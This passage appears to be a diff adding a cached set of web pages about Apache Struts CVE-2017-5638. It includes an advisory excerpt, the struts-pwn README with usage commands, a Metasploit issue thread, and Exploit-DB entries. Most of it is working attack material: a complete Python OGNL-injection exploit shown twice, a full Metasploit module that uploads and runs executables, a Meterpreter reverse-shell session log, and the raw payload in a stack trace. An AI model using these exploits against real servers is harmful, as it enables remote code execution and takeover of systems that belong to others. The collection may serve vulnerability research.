severe when no user interaction is required.\nScope:\nMore severe when a scope change occurs, e.g. one vulnerable component impacts resources in components beyond its security scope.\nConfidentiality:\nMore severe when loss of data confidentiality is highest, measuring the level of data access available to an unauthorized user.\nIntegrity:\nMore severe when loss of data integrity is the highest, measuring the consequence of data modification possible by an unauthorized user.\nAvailability:\nMore severe when the loss of impacted component availability is highest.\nCVSS:3.0/AV:N/AC:L/PR:N/UI:N/S:C/C:H/I:H/A:H/E:H\nEPSS score\n99.994%\nExploit Prediction Scoring System (EPSS)\nThis score estimates the probability of this vulnerability being exploited within the next 30 days.\nData provided by FIRST.\n(100th percentile)\nWeaknesses\nWeakness\nCWE-20\nImproper Input Validation\nThe product receives input or data, but it does not validate or incorrectly validates that the input has the properties that are required to process the data safely and correctly.\nLearn more on MITRE.\nWeakness\nCWE-755\nImproper Handling of Exceptional Conditions\nThe product does not handle or incorrectly handles an exceptional condition.\nLearn more on MITRE.\nCVE ID\nCVE-2017-5638\nGHSA ID\nGHSA-j77q-2qqg-6989\nSource code\napache/struts\nCredits\nsunSUNQ\nAnalyst\nLoading\nChecking history\nUh oh!\nThere was an error while loading. Please reload this page.\nSee something to contribute?\nSuggest improvements for this vulnerability."
+    },
+    "https://github.com/mazen160/struts-pwn": {
+      "text": "GitHub - mazen160/struts-pwn: An exploit for Apache Struts CVE-2017-5638 \u00b7 GitHub\n\nRepository navigation\nstruts-pwn\nPublic\nNotificationsYou must be signed in to change notification settings\nFork132 (132)\nStar445 (445)You must be signed in to star a repository\nAbout\nAn exploit for Apache Struts CVE-2017-5638\nTopics\napachecve-2017-5638exploitstrutsstruts-pwn\nResources\nReadme\nMIT license\nActivity\nStars\n445 stars\nWatchers\n21 watching\nForks\n132 forks\nReport repository\nmaster\nBranchesTags\nGo to file\nCode\nOpen more actions menu\nLatest commit\nHistory\n11 Commits\n11 Commits\nFolders and files\nNameName\nLast commit message\nLast commit date\nLICENSE.txt\nLICENSE.txt\nREADME.md\nREADME.md\nrequirements.txt\nrequirements.txt\nstruts-pwn.py\nstruts-pwn.py\nView all files\nRepository files navigation\nstruts-pwn\nAn exploit for Apache Struts CVE-2017-5638\nUsage\nTesting a single URL.\npython struts-pwn.py --url 'http://example.com/struts2-showcase/index.action' -c 'id'\nTesting a list of URLs.\npython struts-pwn.py --list 'urls.txt' -c 'id'\nChecking if the vulnerability exists against a single URL.\npython struts-pwn.py --check --url 'http://example.com/struts2-showcase/index.action'\nChecking if the vulnerability exists against a list of URLs.\npython struts-pwn.py --check --list 'urls.txt'\nRequirements\nPython2 or Python3\nrequests\nLegal Disclaimer\nThis project is made for educational and ethical testing purposes only. Usage of struts-pwn for attacking targets without prior mutual consent is illegal. It is the end user's responsibility to obey all applicable local, state and federal laws. Developers assume no liability and are not responsible for any misuse or damage caused by this program.\nLicense\nThe project is licensed under MIT License.\nAuthor\nMazin Ahmed\nWebsite: https://mazinahmed.net\nEmail: mazin AT mazinahmed DOT net\nTwitter: https://twitter.com/mazen160\nLinkedin: http://linkedin.com/in/infosecmazinahmed\nAbout\nAn exploit for Apache Struts CVE-2017-5638\nTopics\napachecve-2017-5638exploitstrutsstruts-pwn\nResources\nReadme\nMIT license\nActivity\nStars\n445 stars\nWatchers\n21 watching\nForks\n132 forks\nReport repository\nReleases\nPackages\nUsed by\nContributors\nLanguages"
+    },
+    "https://github.com/rapid7/metasploit-framework/issues/8064": {
+      "text": "CVE-2017-5638 - Apache Struts2 S2-045 \u00b7 Issue #8064 \u00b7 rapid7/metasploit-framework \u00b7 GitHub\n\nRepository navigation\nCVE-2017-5638 - Apache Struts2 S2-045 #8064\nNew issue\nCopy link\nNew issue\nCopy link\nClosed\nClosed\nCVE-2017-5638 - Apache Struts2 S2-045#8064\nCopy link\nDescription\nnixawk\nopened on Mar 7, 2017\nIssue body actions\nPossible Remote Code Execution when performing file upload based on Jakarta Multipart parser.\n...\nIt is possible to perform a RCE attack with a malicious Content-Type value. If the Content-Type value isn't valid an exception is thrown which is then used to display an error message to a user.\n#!/usr/bin/python\n# -*- coding: utf-8 -*-\nimport urllib2\nimport httplib\ndef exploit(url, cmd):\npayload = \"%{(#_='multipart/form-data').\"\npayload += \"(#dm=@ognl.OgnlContext@DEFAULT_MEMBER_ACCESS).\"\npayload += \"(#_memberAccess?\"\npayload += \"(#_memberAccess=#dm):\"\npayload += \"((#container=#context['com.opensymphony.xwork2.ActionContext.container']).\"\npayload += \"(#ognlUtil=#container.getInstance(@com.opensymphony.xwork2.ognl.OgnlUtil@class)).\"\npayload += \"(#ognlUtil.getExcludedPackageNames().clear()).\"\npayload += \"(#ognlUtil.getExcludedClasses().clear()).\"\npayload += \"(#context.setMemberAccess(#dm)))).\"\npayload += \"(#cmd='%s').\" % cmd\npayload += \"(#iswin=(@java.lang.System@getProperty('os.name').toLowerCase().contains('win'))).\"\npayload += \"(#cmds=(#iswin?{'cmd.exe','/c',#cmd}:{'/bin/bash','-c',#cmd})).\"\npayload += \"(#p=new java.lang.ProcessBuilder(#cmds)).\"\npayload += \"(#p.redirectErrorStream(true)).(#process=#p.start()).\"\npayload += \"(#ros=(@org.apache.struts2.ServletActionContext@getResponse().getOutputStream())).\"\npayload += \"(@org.apache.commons.io.IOUtils@copy(#process.getInputStream(),#ros)).\"\npayload += \"(#ros.flush())}\"\ntry:\nheaders = {'User-Agent': 'Mozilla/5.0', 'Content-Type': payload}\nrequest = urllib2.Request(url, headers=headers)\npage = urllib2.urlopen(request).read()\nexcept httplib.IncompleteRead, e:\npage = e.partial\nprint(page)\nreturn page\nif __name__ == '__main__':\nimport sys\nif len(sys.argv) != 3:\nprint(\"[*] struts2_S2-045.py <url> <cmd>\")\nelse:\nprint('[*] CVE: 2017-5638 - Apache Struts2 S2-045')\nurl = sys.argv[1]\ncmd = sys.argv[2]\nprint(\"[*] cmd: %s\\n\" % cmd)\nexploit(url, cmd)\nLab\nPlease install tomcat yourself\nDeplay the vuln struts2 package\nReferences\nhttps://cwiki.apache.org/confluence/display/WW/S2-045\nhttps://www.seebug.org/vuldb/ssvid-92746\n\ud83d\udc4dReact with \ud83d\udc4d1Reacted by 51pwn\nActivity\nNext\nnixawk commented on Mar 7, 2017\nnixawk\non Mar 7, 2017\nContributorAuthor\nMore actions\nI'll give a new pr later.\ncbrnrd commented on Mar 7, 2017\ncbrnrd\non Mar 7, 2017\nLast edited by cbrnrd\nContributor\nMore actions\nCould this be turned into an exploit? (cmd/unix payloads)\nnixawk commented on Mar 7, 2017\nnixawk\non Mar 7, 2017\nContributorAuthor\nMore actions\nmsf exploit(struts_code_exec_jakarta) > show options\nModule options (exploit/multi/http/struts_code_exec_jakarta):\nName Current Setting Required Description\n---- --------------- -------- -----------\nProxies no A proxy chain of format type:host:port[,type:host:port][...]\nRHOST 192.168.206.144 yes The target address\nRPORT 8080 yes The target port\nSSL false no Negotiate SSL/TLS for outgoing connections\nTARGETURI /struts2-showcase/ yes The path to a struts application action\nTMPPATH no Overwrite the temp path for the file upload. Needed if the home directory is not writable.\nVHOST no HTTP server virtual host\nExploit target:\nId Name\n-- ----\n1 Linux Universal\nmsf exploit(struts_code_exec_jakarta) > run\n[*] Started reverse TCP handler on 192.168.206.144:4444\n[*] 192.168.206.144:8080 - Uploading exploit to /tmp/axs6, and executing it.\n[*] Transmitting intermediate stager for over-sized stage...(105 bytes)\n[*] Sending stage (1495599 bytes) to 192.168.206.144\n[*] Meterpreter session 1 opened (192.168.206.144:4444 -> 192.168.206.144:59908) at 2017-03-07 11:18:52 -0500\nmeterpreter > sysinfo\nComputer : sh\nOS : Linux sh 4.6.0-kali1-686-pae #1 SMP Debian 4.6.4-1kali1 (2016-07-21) (i686)\nArchitecture : i686\nMeterpreter : x86/linux\nmeterpreter >\n\ud83d\udc4dReact with \ud83d\udc4d11Reacted by Carter Brainerd, Sam Sanoop, goodgoodstudy-ya, ccw220, Jimson James, Tyler Kozma, Chris Suttles, 51pwn, Adrien PAILHES, Antoine Dahan and 1 more\nxtianus commented on Mar 8, 2017\nxtianus\non Mar 8, 2017\nLast edited by busterb\nMore actions\nMy client's site was hacked yesterday.\nThis was in the log:\nredacted\noli-h commented on Mar 9, 2017\noli-h\non Mar 9, 2017\nMore actions\nSeems to be more an OGNL issue than a Multipart parser issue\nxhavretx commented on Mar 9, 2017\nxhavretx\non Mar 9, 2017\nMore actions\nI've try on my own server but it's doesn't works (An error 500 is displayed).\nI've targeted directly IP address.\nxtianus commented on Mar 9, 2017\nxtianus\non Mar 9, 2017\nMore actions\n@busterb it was a stacktrace cut before showing any customer-related information, just to help you out and show that the problem exists in real life. But you needed to play smart ass at my expense I guess.\nbusterb commented on Mar 9, 2017\nbusterb\non Mar 9, 2017\nLast edited by busterb\nContributor\nMore actions\n@xtianus there was an internal hostname in there, or at least it looked like one to me. I wasn't trying to be a smart ass, apologies if that's how it sounded.\nxtianus commented on Mar 9, 2017\nxtianus\non Mar 9, 2017\nMore actions\nThere was none. You could have edited the hostname-lookalike instead of removing the whole thing, but that wouldn't have attracted 12 smiles I guess.\nlukaszlenart commented on Mar 9, 2017\nlukaszlenart\non Mar 9, 2017\nMore actions\nThe sad news is that this PR was prepared before we even had a chance to inform users about the new versions and it contains PoC reported to us which means we cannot even trust reporters :(\nbusterb commented on Mar 9, 2017\nbusterb\non Mar 9, 2017\nContributor\nMore actions\nMy mistake @xtianus. I removed comment above. Here is the backtrace resurrected for reference:\nWARN o.a.s.d.m.JakartaMultiPartRequest - Unable to parse request\norg.apache.commons.fileupload.FileUploadBase$InvalidContentTypeException: the request doesn't contain a multipart/form-data or multipart/mixed stream,\ncontent type header is %{(#nike='multipart/form-data').(#dm=@ognl.OgnlContext@DEFAULT_MEMBER_ACCESS).(#_memberAccess?(#_memberAccess=#dm):\n((#container=#context['com.opensymphony.xwork2.ActionContext.container']).\n(#ognlUtil=#container.getInstance(@com.opensymphony.xwork2.ognl.OgnlUtil@class)).\n(#ognlUtil.getExcludedPackageNames().clear()).(#ognlUtil.getExcludedClasses().clear()).\n(#context.setMemberAccess(#dm)))).(#cmd='whoami').(#iswin=\n(@java.lang.System@getProperty('os.name').toLowerCase().contains('win'))).(#cmds=(#iswin?\n{'cmd.exe','/c',#cmd}:{'/bin/bash','-c',#cmd})).(#p=new java.lang.ProcessBuilder(#cmds)).\n(#p.redirectErrorStream(true)).(#process=#p.start()).(#ros=\n(@org.apache.struts2.ServletActionContext@getResponse().getOutputStream())).\n(@org.apache.commons.io.IOUtils@copy(#process.getInputStream(),#ros)).(#ros.flush())}\nat org.apache.commons.fileupload.FileUploadBase$FileItemIteratorImpl.<init>(FileUploadBase.java:947) ~[commons-fileupload-1.3.1.jar:1.3.1]\nat org.apache.commons.fileupload.FileUploadBase.getItemIterator(FileUploadBase.java:310) ~[commons-fileupload-1.3.1.jar:1.3.1]\nat org.apache.commons.fileupload.FileUploadBase.parseRequest(FileUploadBase.java:334) ~[commons-fileupload-1.3.1.jar:1.3.1]\nat org.apache.struts2.dispatcher.multipart.JakartaMultiPartRequest.parseRequest(JakartaMultiPartRequest.java:188) ~[struts2-core-2.3.24.1.jar:2.3.24.1]\nat org.apache.struts2.dispatcher.multipart.JakartaMultiPartRequest.processUpload(JakartaMultiPartRequest.java:127) ~[struts2-core-2.3.24.1.jar:2.3.24.1]\nat org.apache.struts2.dispatcher.multipart.JakartaMultiPartRequest.parse(JakartaMultiPartRequest.java:92) ~[struts2-core-2.3.24.1.jar:2.3.24.1]\nat org.apache.struts2.dispatcher.multipart.MultiPartRequestWrapper.<init>(MultiPartRequestWrapper.java:84) [struts2-core-2.3.24.1.jar:2.3.24.1]\nat org.apache.struts2.dispatcher.Dispatcher.wrapRe"
+    },
+    "https://www.exploit-db.com/exploits/41570": {
+      "text": "Apache Struts 2.3.5 < 2.3.31 / 2.5 < 2.5.10 - 'Content-Type' Remote Code Execution (RCE) - JSP webapps Exploit\n\nExploit Database\nExploits\nGHDB\nPapers\nShellcodes\nSearch EDB\nSearchSploit Manual\nSubmissions\nOnline Training\nApache Struts 2.3.5 < 2.3.31 / 2.5 < 2.5.10 - 'Content-Type' Remote Code Execution (RCE)\nEDB-ID:\n41570\nCVE:\n2017-5638\nEDB Verified:\nAuthor:\nVex Woo\nType:\nwebapps\nExploit:\n/\nPlatform:\nJSP\nDate:\n2017-03-07\nVulnerable App:\n#!/usr/bin/python\n# -*- coding: utf-8 -*-\nimport urllib2\nimport httplib\ndef exploit(url, cmd):\npayload = \"%{(#_='multipart/form-data').\"\npayload += \"(#dm=@ognl.OgnlContext@DEFAULT_MEMBER_ACCESS).\"\npayload += \"(#_memberAccess?\"\npayload += \"(#_memberAccess=#dm):\"\npayload += \"((#container=#context['com.opensymphony.xwork2.ActionContext.container']).\"\npayload += \"(#ognlUtil=#container.getInstance(@com.opensymphony.xwork2.ognl.OgnlUtil@class)).\"\npayload += \"(#ognlUtil.getExcludedPackageNames().clear()).\"\npayload += \"(#ognlUtil.getExcludedClasses().clear()).\"\npayload += \"(#context.setMemberAccess(#dm)))).\"\npayload += \"(#cmd='%s').\" % cmd\npayload += \"(#iswin=(@java.lang.System@getProperty('os.name').toLowerCase().contains('win'))).\"\npayload += \"(#cmds=(#iswin?{'cmd.exe','/c',#cmd}:{'/bin/bash','-c',#cmd})).\"\npayload += \"(#p=new java.lang.ProcessBuilder(#cmds)).\"\npayload += \"(#p.redirectErrorStream(true)).(#process=#p.start()).\"\npayload += \"(#ros=(@org.apache.struts2.ServletActionContext@getResponse().getOutputStream())).\"\npayload += \"(@org.apache.commons.io.IOUtils@copy(#process.getInputStream(),#ros)).\"\npayload += \"(#ros.flush())}\"\ntry:\nheaders = {'User-Agent': 'Mozilla/5.0', 'Content-Type': payload}\nrequest = urllib2.Request(url, headers=headers)\npage = urllib2.urlopen(request).read()\nexcept httplib.IncompleteRead, e:\npage = e.partial\nprint(page)\nreturn page\nif __name__ == '__main__':\nimport sys\nif len(sys.argv) != 3:\nprint(\"[*] struts2_S2-045.py <url> <cmd>\")\nelse:\nprint('[*] CVE: 2017-5638 - Apache Struts2 S2-045')\nurl = sys.argv[1]\ncmd = sys.argv[2]\nprint(\"[*] cmd: %s\\n\" % cmd)\nexploit(url, cmd)\nTags:\nAdvisory/Source:\nLink\nDatabases\nLinks\nSites\nSolutions\nExploits\nSearch Exploit-DB\nOffSec\nCourses and Certifications\nGoogle Hacking\nSubmit Entry\nKali Linux\nLearn Subscriptions\nPapers\nSearchSploit Manual\nVulnHub\nOffSec Cyber Range\nShellcodes\nExploit Statistics\nProving Grounds\nPenetration Testing Services\nDatabases\nExploits\nGoogle Hacking\nPapers\nShellcodes\nLinks\nSearch Exploit-DB\nSubmit Entry\nSearchSploit Manual\nExploit Statistics\nSites\nOffSec\nKali Linux\nVulnHub\nSolutions\nCourses and Certifications\nLearn Subscriptions\nOffSec Cyber Range\nProving Grounds\nPenetration Testing Services"
+    },
+    "https://www.exploit-db.com/exploits/41614": {
+      "text": "Apache Struts 2.3.5 < 2.3.31 / 2.5 < 2.5.10 - 'Jakarta' Multipart Parser OGNL Injection (Metasploit) - Multiple remote Exploit\n\nExploit Database\nExploits\nGHDB\nPapers\nShellcodes\nSearch EDB\nSearchSploit Manual\nSubmissions\nOnline Training\nApache Struts 2.3.5 < 2.3.31 / 2.5 < 2.5.10 - 'Jakarta' Multipart Parser OGNL Injection (Metasploit)\nEDB-ID:\n41614\nCVE:\n2017-5638\nEDB Verified:\nAuthor:\nMetasploit\nType:\nremote\nExploit:\n/\nPlatform:\nMultiple\nDate:\n2017-03-15\nVulnerable App:\n##\n# This module requires Metasploit: http://metasploit.com/download\n# Current source: https://github.com/rapid7/metasploit-framework\n##\nrequire 'msf/core'\nclass MetasploitModule < Msf::Exploit::Remote\nRank = ExcellentRanking\ninclude Msf::Exploit::Remote::HttpClient\ninclude Msf::Exploit::EXE\ndef initialize(info = {})\nsuper(update_info(info,\n'Name' => 'Apache Struts Jakarta Multipart Parser OGNL Injection',\n'Description' => %q{\nThis module exploits a remote code execution vunlerability in Apache Struts\nversion 2.3.5 - 2.3.31, and 2.5 - 2.5.10. Remote Code Execution can be performed\nvia http Content-Type header.\nNative payloads will be converted to executables and dropped in the\nserver's temp dir. If this fails, try a cmd/* payload, which won't\nhave to write to the disk.\n},\n'Author' => [\n'Nike.Zheng', # PoC\n'Nixawk', # Metasploit module\n'Chorder', # Metasploit module\n'egypt', # combining the above\n'Jeffrey Martin', # Java fu\n],\n'References' => [\n['CVE', '2017-5638'],\n['URL', 'https://cwiki.apache.org/confluence/display/WW/S2-045']\n],\n'Privileged' => true,\n'Targets' => [\n[\n'Universal', {\n'Platform' => %w{ unix windows linux },\n'Arch' => [ ARCH_CMD, ARCH_X86, ARCH_X64 ],\n},\n],\n],\n'DisclosureDate' => 'Mar 07 2017',\n'DefaultTarget' => 0))\nregister_options(\n[\nOpt::RPORT(8080),\nOptString.new('TARGETURI', [ true, 'The path to a struts application action', '/struts2-showcase/' ]),\n]\n)\nregister_advanced_options(\n[\nOptString.new('HTTPMethod', [ true, 'The HTTP method to send in the request. Cannot contain spaces', 'GET' ])\n]\n)\n@data_header = \"X-#{rand_text_alpha(4)}\"\nend\ndef check\nvar_a = rand_text_alpha_lower(4)\nognl = \"\"\nognl << %q|(#os=@java.lang.System@getProperty('os.name')).|\nognl << %q|(#context['com.opensymphony.xwork2.dispatcher.HttpServletResponse'].addHeader('|+var_a+%q|', #os))|\nbegin\nresp = send_struts_request(ognl)\nrescue Msf::Exploit::Failed\nreturn Exploit::CheckCode::Unknown\nend\nif resp && resp.code == 200 && resp.headers[var_a]\nvprint_good(\"Victim operating system: #{resp.headers[var_a]}\")\nExploit::CheckCode::Vulnerable\nelse\nExploit::CheckCode::Safe\nend\nend\ndef exploit\ncase payload.arch.first\n#when ARCH_JAVA\n# datastore['LHOST'] = nil\n# resp = send_payload(payload.encoded_jar)\nwhen ARCH_CMD\nresp = execute_command(payload.encoded)\nelse\nresp = send_payload(generate_payload_exe)\nend\nrequire'pp'\npp resp.headers if resp\nend\ndef send_struts_request(ognl, extra_header: '')\nuri = normalize_uri(datastore[\"TARGETURI\"])\ncontent_type = \"%{(#_='multipart/form-data').\"\ncontent_type << \"(#dm=@ognl.OgnlContext@DEFAULT_MEMBER_ACCESS).\"\ncontent_type << \"(#_memberAccess?\"\ncontent_type << \"(#_memberAccess=#dm):\"\ncontent_type << \"((#container=#context['com.opensymphony.xwork2.ActionContext.container']).\"\ncontent_type << \"(#ognlUtil=#container.getInstance(@com.opensymphony.xwork2.ognl.OgnlUtil@class)).\"\ncontent_type << \"(#ognlUtil.getExcludedPackageNames().clear()).\"\ncontent_type << \"(#ognlUtil.getExcludedClasses().clear()).\"\ncontent_type << \"(#context.setMemberAccess(#dm)))).\"\ncontent_type << ognl\ncontent_type << \"}\"\nheaders = { 'Content-Type' => content_type }\nif extra_header\nheaders[@data_header] = extra_header\nend\n#puts content_type.gsub(\").\", \").\\n\")\n#puts\nresp = send_request_cgi(\n'uri' => uri,\n'method' => datastore['HTTPMethod'],\n'headers' => headers\n)\nif resp && resp.code == 404\nfail_with(Failure::BadConfig, 'Server returned HTTP 404, please double check TARGETURI')\nend\nresp\nend\ndef execute_command(cmd)\nognl = ''\nognl << %Q|(#cmd=@org.apache.struts2.ServletActionContext@getRequest().getHeader('#{@data_header}')).|\n# You can add headers to the server's response for debugging with this:\n#ognl << %q|(#r=#context['com.opensymphony.xwork2.dispatcher.HttpServletResponse']).|\n#ognl << %q|(#r.addHeader('decoded',#cmd)).|\nognl << %q|(#os=@java.lang.System@getProperty('os.name')).|\nognl << %q|(#cmds=(#os.toLowerCase().contains('win')?{'cmd.exe','/c',#cmd}:{'/bin/sh','-c',#cmd})).|\nognl << %q|(#p=new java.lang.ProcessBuilder(#cmds)).|\nognl << %q|(#p.redirectErrorStream(true)).|\nognl << %q|(#process=#p.start())|\nsend_struts_request(ognl, extra_header: cmd)\nend\ndef send_payload(exe)\nognl = \"\"\nognl << %Q|(#data=@org.apache.struts2.ServletActionContext@getRequest().getHeader('#{@data_header}')).|\nognl << %Q|(#f=@java.io.File@createTempFile('#{rand_text_alpha(4)}','.exe')).|\n#ognl << %q|(#r=#context['com.opensymphony.xwork2.dispatcher.HttpServletResponse']).|\n#ognl << %q|(#r.addHeader('file',#f.getAbsolutePath())).|\nognl << %q|(#f.setExecutable(true)).|\nognl << %q|(#f.deleteOnExit()).|\nognl << %q|(#fos=new java.io.FileOutputStream(#f)).|\n# Using stuff from the sun.* package here means it likely won't work on\n# non-Oracle JVMs, but the b64 decoder in Apache Commons doesn't seem to\n# work and I don't see a better way of getting binary data onto the\n# system. =/\nognl << %q|(#d=new sun.misc.BASE64Decoder().decodeBuffer(#data)).|\nognl << %q|(#fos.write(#d)).|\nognl << %q|(#fos.close()).|\nognl << %q|(#p=new java.lang.ProcessBuilder({#f.getAbsolutePath()})).|\nognl << %q|(#p.start()).|\nognl << %q|(#f.delete())|\nsend_struts_request(ognl, extra_header: [exe].pack(\"m\").delete(\"\\n\"))\nend\nend\n=begin\nDoesn't work:\nognl << %q|(#cl=new java.net.URLClassLoader(new java.net.URL[]{#f.toURI().toURL()})).|\nognl << %q|(#c=#cl.loadClass('metasploit.Payload')).|\nognl << %q|(#m=@ognl.OgnlRuntime@getMethods(#c,'main',true).get(0)).|\nognl << %q|(#r.addHeader('meth',#m.toGenericString())).|\nognl << %q|(#m.invoke(null,null)).|\n#ognl << %q|(#m=#c.getMethod('run',@java.lang.Class@forName('java.lang.Object'))).| # java.lang.IllegalArgumentException: java.lang.ClassCastException@58ce5ef0\n#ognl << %q|(#m=#c.getMethod('run',@java.lang.Class@forName('java.lang.String'))).| # java.lang.IllegalArgumentException: java.lang.ClassCastException@58ce5ef0\n#ognl << %q|(#m=#c.getMethod('run',@java.lang.Class@forName('[Ljava.lang.Object;'))).| # java.lang.IllegalArgumentException: java.lang.ClassCastException@58ce5ef0\n#ognl << %q|(#m=#c.getMethod('run',@java.lang.Class@forName('[Ljava.lang.String;'))).| # java.lang.IllegalArgumentException: java.lang.ClassCastException@58ce5ef0\n#ognl << %q|(#m=#c.getMethod('run',new java.lang.Class[]{})).|\n#ognl << %q|(#m=#c.getMethod('run',new java.lang.Class[]{@java.lang.Class@forName('java.lang.Object')})).|\n#ognl << %q|(#m=#c.getMethod('run',new java.lang.Class[]{@java.lang.Class@forName('java.lang.String')})).|\n#ognl << %q|(#m=#c.getMethod('run',new java.lang.Class[]{@java.lang.Class@forName('java.lang.String')})).| # java.lang.IllegalArgumentException: java.lang.ClassCastException@16e2d926\n#ognl << %q|(#m=#c.getMethod('run',new java.lang.Class[]{@java.lang.Class@forName('[Ljava.lang.Object;')})).|\n#ognl << %q|(#m=#c.getMethod('run',new java.lang.Class[]{@java.lang.Class@forName('[Ljava.lang.String;')})).| # java.lang.IllegalArgumentException: java.lang.ClassCastException@684b3dfd\n#ognl << %q|(#m=#c.getMethod('run',new java.lang.Class[]{null})).|\n#ognl << %q|(#m=#c.getMethod('run',new java.lang.Object[]{@java.lang.Class@forName('java.lang.Object')})).|\n#ognl << %q|(#m=#c.getMethod('run',new java.lang.Object[]{@java.lang.Class@forName('java.lang.String')})).| # java.lang.IllegalArgumentException: java.lang.ClassCastException@16e2d926\n#ognl << %q|(#m=#c.getMethod('run',new java.lang.Object[]{@java.lang.Class@forName('[Ljava.lang.Object;')})).|\n#ognl << %q|(#m=#c.getMethod('run',new java.lang.Object[]{@java.lang.Class@forName('[Ljava.lang.String;')})).| # java.lang.IllegalArgumentException: java.lang.ClassCastException@"
+    },
+    "https://www.exploit-db.com/exploits/41614/": {
+      "redirect_to": "https://www.exploit-db.com/exploits/41614"
+    }
+  },
+  "recorded_at": "2026-12-12"
+}
